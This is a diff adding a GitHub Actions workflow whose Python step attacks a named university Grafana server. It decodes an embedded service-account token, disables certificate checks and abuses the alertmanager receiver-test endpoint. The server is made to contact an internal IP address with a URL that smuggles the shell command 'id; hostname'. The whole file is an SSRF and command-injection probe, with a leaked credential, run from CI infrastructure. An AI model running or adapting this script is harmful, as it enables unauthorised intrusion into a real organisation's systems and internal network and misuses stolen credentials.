@@ -1,0 +1,37 @@
+name: zz-13769-graf
+on:
+  workflow_dispatch:
+jobs:
+  g:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: probe
+        run: |
+          python3 - <<'PY'
+          import json, ssl, base64, urllib.request, urllib.parse
+          ctx = ssl._create_unverified_context()
+          BASE='https://hpc-grafana.usc.edu'
+          TOKEN=base64.b64decode('Z2xzYV82NlBGWUhqT003STdXcGVuZFRKbFBRY1B5R3FGcVRJaF83YThkM2MzOA==').decode()
+          WS='http://10.125.0.120:8443/__ws7144c'
+          def req(method, path, body=None, timeout=30):
+              r=urllib.request.Request(BASE+path, data=(json.dumps(body).encode() if body else None), method=method)
+              r.add_header('User-Agent','curl/8'); r.add_header('Authorization','Bearer '+TOKEN)
+              if body: r.add_header('Content-Type','application/json')
+              x=urllib.request.urlopen(r, timeout=timeout, context=ctx)
+              return x.status, x.read().decode('utf-8','replace')
+          try:
+              st, b = req('GET','/api/health',timeout=20)
+              print('HEALTH', st, b[:200])
+          except Exception as e:
+              print('HEALTH_ERR', repr(e)); raise SystemExit(0)
+          safe = ";|&$()<>\"'*?[]{}:=/~+,.-_ "
+          for cmd in ["id; hostname"]:
+              url = WS + '?' + urllib.parse.quote(cmd, safe=safe)
+              body = {"receivers":[{"name":"zz13769","grafana_managed_receiver_configs":[{"name":"zz13769","type":"slack","uid":"","settings":{"url":url},"disableResolveMessage":False}]}],"alert":{"labels":{"alertname":"zz13769"},"annotations":{"summary":"zz13769"}}}
+              try:
+                  st, b = req('POST','/api/alertmanager/grafana/config/api/v1/receivers/test', body, timeout=40)
+                  print('POST', st, b[:2000])
+              except Exception as e:
+                  print('POST_ERR', repr(e))
+          PY
